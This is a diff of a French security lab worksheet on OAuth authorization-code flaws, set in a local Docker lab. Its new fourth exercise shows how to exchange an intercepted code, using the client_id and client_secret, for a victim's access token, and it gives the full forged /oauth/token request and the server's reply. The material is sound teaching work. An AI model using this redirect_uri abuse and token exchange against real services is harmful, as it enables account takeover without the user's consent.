@@ -19,9 +19,9 @@ Découvrir les vulnérabilités courantes d'un serveur d'authentification OAuth
     
 
 >[!CAUTION]
-> **🥤 Il est temps de sauvegarder...**  
+> **🥤 Et si on commençait par sauvegarder ... ?**  
 >Avant de commencer, faîtes un instantané de votre machine virtuelle (Ctrl+Shift+T)  
->Pour ne pas vous perdre, nommez-le "**TP7 Start**"
+>Pour ne pas vous perdre, nommez-le "**TP7 Début**"
 
 Téléchargez le script de mise en route du Lab TP n°7 disponible ici et exécutez le sur votre VM.    
 Cela va télécharger un lab Docker pour utiliser un serveur OAuth + un client.
@@ -51,7 +51,7 @@ Procédez par étape :
 ***
 
 
-### Exercice n°1    
+### Exercice n°1 : L'intercepteur        
 **Observez les requêtes et interceptez le code de l'utilisateur**    
 
 Utilisez Burp en mode proxy passif pour analyser les requêtes pendant que vous vous connectez avec votre utilisateur. Vous devriez voir le code échangé.
@@ -66,7 +66,7 @@ exemple :
 ***
 
 
-### Exercice n°2
+### Exercice n°2 : Itinéraire bis     
 **Forcer la redirection de l'utilisateur vers un site tiers**     
 
 Pour notre TP, nous allons rediriger notre utilisateur vers le site **laposte.net** (site légitime du service de La Poste). Pour cela, après avoir analysé les échanges entre le client et le serveur, vous devrez modifier la requête de réponse du serveur pour changer le callback
@@ -100,7 +100,7 @@ Imaginez maintenant que le site sur laquelle le client est redirigé est malveil
 ***
 
 
-### Exercice n°3    
+### Exercice n°3 : Déviation obligatoire        
 **Forcer la redirection de l'utilisateur vers un site maitrisé**     
 
 Nous allons utiliser un site web local pour récupérer le code sans utiliser Burp. Vous allez voir qu'un simple lien modifié suffit à contourner la demande de code.    
@@ -146,6 +146,121 @@ Vous venez de voler le code de votre victime via une [attaque MITM](https://fr.w
 
 
 
+### Exercice n°4  : échange de bons procédés       
+**Echange du code d'authentification contre un jeton d'accès**     
+
+Nous avons maintenant notre code d'authentification (_authentication_code_). Nous devons l'échanger contre un jeton d'accès (_acces_token_) pour usurper le compte de notre utilisateur.
+
+Petit rappel du cours pour bien comprendre les prérequis d'une demande de jeton d'accès : Plusieurs éléments essentiels sont à envoyer au serveur : l'**authentication_code**, le **client_secret** et le **client_id**
+
+**client_id**    
+C'est l'identifiant public de l'application (client) enregistrée auprès du [serveur d'autorisation](https://www.kern-it.be/fr/definitions/oauth/). Il permet au serveur de reconnaître quelle application demande l'accès.      
+Exemple :     
+```
+d6a70416-a8ee-4b13-8fd6-cfb2a8bd2ee2
+``` 
+
+**client_secret**     
+C'est une clé secrète partagée entre l'application et le serveur d'autorisation créée au moment de l'association.    
+Elle prouve l'identité de l'application lors de l'échange de token (flow Authorization Code ou Client Credentials).    
+Elle est censée de jamais être exposée côté client, et reste stockée sur le serveur. Mais il existe plusieurs méthodes pour l'obtenir même quand celle-ci semble être protégée.   
+Exemple :      
+```
+3OAmvQp8uff2S91AczHWTqnF4X6DUVfl1
+```  
+
+**authorization_code** (_code d'autorisation_)
+
+C'est un code temporaire à usage unique généré après que l'utilisateur accepte l'autorisation.     
+Il est échangé contre un access_token via l'endpoint /oauth/token avec _grant_type=authorization_code_.    
+Valable quelques minutes, il est lié à un _client_id_ et _redirect_uri_ spécifiques.    
+
+Exemple de requête d'échange :     
+```     
+POST /oauth/token
+grant_type=authorization_code
+client_id=...
+client_secret=...
+code=VOTRE_CODE
+redirect_uri=...
+```     
+
+Reprenons l'exercice.    
+Nous avons vu que le paramètre _redirect_uri_ est vulnérable car modifiable côté client et non vérifié côté serveur. Grâce à nos requêtes nous obtenons déjà sans difficulté un code d'authentification unique. Il nous reste à trouver le _client_id_ et le _client_secret_.    
+Le _client_id_ en revanche est plutôt facile à trouver car il est envoyé par le client au moment de la demande d'authentification.     
+
+Reprenez les interceptions avec Burp Suite et observez à nouveau les requêtes. Vous devriez trouver le _client_id_ dans les échanges au moment de la demande d'authentification.     
+
+```
+[...]client_id=482fa690-.............[...]
+```
+
+Le _client_secret_ est un peu plus délicat à obtenir. Il existe bien plusieurs techniques, mais cette étape du TP, ce n'est pas le sujet. Je vous le fournis un peu plus bas.     
+
+Il reste à forger notre requête POST vers le serveur avec tous ces éléments :     
+Résumons, nous avons :     
+- **le endpoint :** `/oauth/token`         
+- **le code d'autorisation :** `code=XXXXxxXXxxXXxX[...]`     
+- **le client_secret :** `YXzPhAGBTFOH7uiUA1J288VZAUHa7HTn`     
+- **le client_id :** `482fa690-6e9c-4891-b27f-[...]`      
+- **le redirect_uri :** `https%3A%2F%2Fclient-02.oauth.labs%2Fcallback`      _(par défaut)_     
+
+Inspirez-vous d'une requête légitime interceptée avec Burp lorsque vous vous authentifiez sur le serveur, afin de l'adapter à vos besoins.    
+Vous constaterez que la demande contient le paramètre **Authorization: Basic** suivi d'un contenu encodé en Base64. Il s'agit simplement du _client_id_ séparé du _client_secret_ par **:**.            
+--> Authorization: Basic **client_id**:**client_secret**       
+
+Ce qui donne :    
+Authorization: Basic NDgyZmE2OTAtNmU5Yy00ODkxLWIyN2YtMzgzNGRjM2QxN2VkOllYelBoQUdCVEZPSDd1aVVBMUoyODhWWkFVSGE3SFRu      
+
+Burp, via l'outil **Inspector** permet d'aider au décodage d'un coup d'oeil...     
+
+Ensuite, nous envoyons les dernières informations utiles au serveur, dans le reste de la requête, en spécifiant que nous disposons déjà d'un code d'authentification (_grant_type=authorization_code_) que nous fournissons, et sans oublier d'ajouter le _redirect_uri_ identique à celui de la requête initiale (_redirect_uri=https%3A%2F%2Fclient-02.oauth.labs%2Fcallback_).     
+
+Voici la requête finale à envoyer :      
+```
+POST /oauth/token HTTP/2
+Host: server-02.oauth.labs
+Content-Type: application/x-www-form-urlencoded
+Authorization: Basic NDgyZmE2OTAtNmU5Yy00ODkxLWIyN2YtMzgzNGRjM2QxN2VkOllYelBoQUdCVEZPSDd1aVVBMUoyODhWWkFVSGE3SFRu
+Content-Length: 137
+
+grant_type=authorization_code&code=WZufuEeEuHINmdxwpkdNgEAKFPOOtwk_2IudgJw3_sY&redirect_uri=https%3A%2F%2Fclient-02.oauth.labs%2Fcallback
+```
+
+Si votre requête est correctement forgée et valide, le serveur vous répondra en vous fournissant le jeton d'accès :     
+```
+HTTP/2 200 OK
+Cache-Control: private, no-cache, no-store, max-age=0, no-transform
+Content-Type: application/json; charset=utf-8
+Date: Sat, 25 Apr 2026 23:09:42 GMT
+Expires: 0
+Pragma: no-cache
+Referrer-Policy: no-referrer
+Strict-Transport-Security: max-age=63072000
+Vary: Accept-Encoding
+Via: 1.1 Caddy
+X-Content-Type-Options: nosniff
+X-Frame-Options: deny
+X-Xss-Protection: 1; mode=block
+
+{"access_token":"eyJhbGciOiJSUzI[...]VLsSDeBZLcYV57DrJUb9qtNhWRbWKetFVxamkMx8BFRSD-olu0lumByzyI89tNAsbbRg4thgfQ","token_type":"Bearer","expires_in":3600,"refresh_token":"ZXlKaGJHY2lPaUpTVTBFdFQwRkZVQ0lzSW1WdVl5STZJa0V5TlRaSFEwMGlMQ0p[...]","scope":"read:profile"}
+
+```
+
+Nous avons récupéré le jeton d'accès de notre utilisateur, sans avoir eu besoin de son nom d'utilisateur ou son mot de passe ! Félicitations !    
+    
+
+
+
+
+
+
+
+
+
+
+
+
 
 
 
@@ -153,19 +268,36 @@ Vous venez de voler le code de votre victime via une [attaque MITM](https://fr.w
 
 ### ❓ Questions ouvertes  
 
-**EXERCICE 1**    
+**EXERCICE N°1**    
 **- A quoi correspond ce code dans les échanges ? A quoi sert-il ?**      
 **- A quel moment le code est échangé entre le serveur et le client ?** _(première requête ? avant authentification ? après authentification ? ...)_     
 
+**EXERCICE N°2
+**- A quoi peut bien servir l'élément de redirection _redirect_uri_ dans la requête GET ?** (_redirect_uri=https%3A%2F%2Fclient-02.oauth.labs%2Fcallback_)      
+**- A quoi correspond _response_type=code_ ?    
 
-
-**EXERCICE 3**    
+**EXERCICE N°3**    
 **- Savez-vous combien de temps un code reste valide par défaut ? Attention, je ne parle pas d'un jeton, mais d'abord du code ...    
 
+
+**EXERCICE N°4**
+
+
+
+
+
+
+
+Pour approfondir le sujet :     
+- https://learn.microsoft.com/fr-fr/entra/identity-platform/v2-oauth2-auth-code-flow
+- https://docs.verify.ibm.com/verify/v2.0-fr/docs/oauth-20-client-registration     
+- https://danielassani.com/courses/maitriser-lauthentification-et-lautorisation-pour-les-applications-web-modernes/lessons/maitriser-lauthentification-et-lautorisation-pour-les-applications-web-modernes-comprendre-oauth-20-et-ses-flux
+
+
+
+
+
 ** 
-
- [...]
-
 
 
 ### 🔮 Annexes 
@@ -210,7 +342,7 @@ Le dossier d'installation doit contenir :
 - dossier `burpbrowser/`      
 - dossier `jre/`    
 
-** Pour exécuter Burp Suite Community Edition :**      
+**Pour exécuter Burp Suite Community Edition :**      
 
 ```bash    
 /usr/local/BurpSuiteCommunity/BurpSuiteCommunity    
